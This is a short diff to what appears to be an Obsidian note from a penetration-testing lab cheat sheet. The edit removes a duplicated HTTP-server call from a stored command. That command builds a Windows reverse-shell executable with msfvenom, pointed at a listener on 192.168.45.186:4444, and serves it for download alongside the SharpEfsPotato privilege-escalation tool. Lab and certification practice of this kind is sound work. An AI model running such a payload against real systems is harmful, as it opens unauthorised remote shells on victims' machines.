@@ -2,7 +2,7 @@
 
 Prepare shell.exe (msfvenom) Port 4444 + SharpEfsPotato and Serve on server
 ```dataviewjs
-const command = `cd ~/Desktop/Tools/Windows/SharpEfsPotato && msfvenom -p windows/x64/shell_reverse_tcp LPORT=4444 LHOST=192.168.45.186 -f exe -o shell.exe && python -m http.server 80 && python -m http.server 80`;
+const command = `cd ~/Desktop/Tools/Windows/SharpEfsPotato && msfvenom -p windows/x64/shell_reverse_tcp LPORT=4444 LHOST=192.168.45.186 -f exe -o shell.exe && python -m http.server 80`;
 
 const button = dv.container.createEl("button", {
     text: command
